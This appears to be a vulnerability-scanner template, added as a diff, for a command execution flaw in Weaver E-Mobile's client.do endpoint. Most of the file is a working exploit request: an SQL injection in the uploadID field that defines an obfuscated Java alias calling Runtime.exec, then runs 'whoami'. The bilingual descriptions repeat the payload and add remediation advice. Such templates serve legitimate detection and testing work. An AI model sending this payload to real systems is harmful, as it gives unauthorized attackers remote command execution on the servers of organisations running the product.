@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0244
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /client.do
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryTm8YXcJeyKDClbU7'
+    PostData: |-
+      ------WebKitFormBoundaryTm8YXcJeyKDClbU7
+      Content-Disposition: form-data; name="method"
+
+      getupload
+      ------WebKitFormBoundaryTm8YXcJeyKDClbU7
+      Content-Disposition: form-data; name="uploadID"
+
+      1';CREATE ALIAS if not exists MzSNqKsZTagmf AS CONCAT('void e(String cmd) throws java.la','ng.Exception{','Object curren','tRequest = Thre','ad.currentT','hread().getConte','xtClass','Loader().loadC','lass("com.caucho.server.dispatch.ServletInvocation").getMet','hod("getContextRequest").inv','oke(null);java.la','ng.reflect.Field _responseF = currentRequest.getCl','ass().getSuperc','lass().getDeclar','edField("_response");_responseF.setAcce','ssible(true);Object response = _responseF.get(currentRequest);java.la','ng.reflect.Method getWriterM = response.getCl','ass().getMethod("getWriter");java.i','o.Writer writer = (java.i','o.Writer)getWriterM.inv','oke(response);java.ut','il.Scan','ner scan','ner = (new java.util.Scann','er(Runt','ime.getRunt','ime().ex','ec(cmd).getInput','Stream())).useDelimiter("\\A");writer.write(scan','ner.hasNext()?sca','nner.next():"");}');CALL MzSNqKsZTagmf('whoami');--
+      ------WebKitFormBoundaryTm8YXcJeyKDClbU7--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - weaver
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微E-Mobile-client.do存在命令执行漏洞
+    Description: "```\nPOST /client.do HTTP/1.1\nHost: \nAccept-Encoding: gzip, deflate\nAccept: */*\nAccept-Language: en\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36\nConnection: close\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryTm8YXcJeyKDClbU7\n\n------WebKitFormBoundaryTm8YXcJeyKDClbU7\nContent-Disposition: form-data; name=\"method\"\n\ngetupload\n------WebKitFormBoundaryTm8YXcJeyKDClbU7\nContent-Disposition: form-data; name=\"uploadID\"\n\n1';CREATE ALIAS if not exists MzSNqKsZTagmf AS CONCAT('void e(String cmd) throws java.la','ng.Exception{','Object curren','tRequest = Thre','ad.currentT','hread().getConte','xtClass','Loader().loadC','lass(\"com.caucho.server.dispatch.ServletInvocation\").getMet','hod(\"getContextRequest\").inv','oke(null);java.la','ng.reflect.Field _responseF = currentRequest.getCl','ass().getSuperc','lass().getDeclar','edField(\"_response\");_responseF.setAcce','ssible(true);Object response = _responseF.get(currentRequest);java.la','ng.reflect.Method getWriterM = response.getCl','ass().getMethod(\"getWriter\");java.i','o.Writer writer = (java.i','o.Writer)getWriterM.inv','oke(response);java.ut','\n响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。\n回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。\n扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。"
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹："Weaver E-Mobile"
+  en:
+    Name: Weaver E-Mobile client.do Command Execution Vulnerability
+    Description: "```\nPOST /client.do HTTP/1.1\nHost: \nAccept-Encoding: gzip, deflate\nAccept: */*\nAccept-Language: en\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.69 Safari/537.36\nConnection: close\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryTm8YXcJeyKDClbU7\n\n------WebKitFormBoundaryTm8YXcJeyKDClbU7\nContent-Disposition: form-data; name=\"method\"\n\ngetupload\n------WebKitFormBoundaryTm8YXcJeyKDClbU7\nContent-Disposition: form-data; name=\"uploadID\"\n\n1';CREATE ALIAS if not exists MzSNqKsZTagmf AS CONCAT('void e(String cmd) throws java.la','ng.Exception{','Object curren','tRequest = Thre','ad.currentT','hread().getConte','xtClass','Loader().loadC','lass(\"com.caucho.server.dispatch.ServletInvocation\").getMet','hod(\"getContextRequest\").inv','oke(null);java.la','ng.reflect.Field _responseF = currentRequest.getCl','ass().getSuperc','lass().getDeclar','edField(\"_response\");_responseF.setAcce','ssible(true);Object response = _responseF.get(currentRequest);java.la','ng.reflect.Method getWriterM = response.getCl','ass().getMethod(\"getWriter\");java.i','o.Writer writer = (java.i','o.Writer)getWriterM.inv','oke(response);java.ut','\nThe response body contains the output of `whoami` (a Windows account name) — command execution results echoed back, which is hard evidence.\nThe echo signature is short; false positives are possible if the page itself contains the same text (please review hit evidence manually); for targets without output, switch to an OOB (callback) template instead."
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke with argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: "Weaver E-Mobile"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
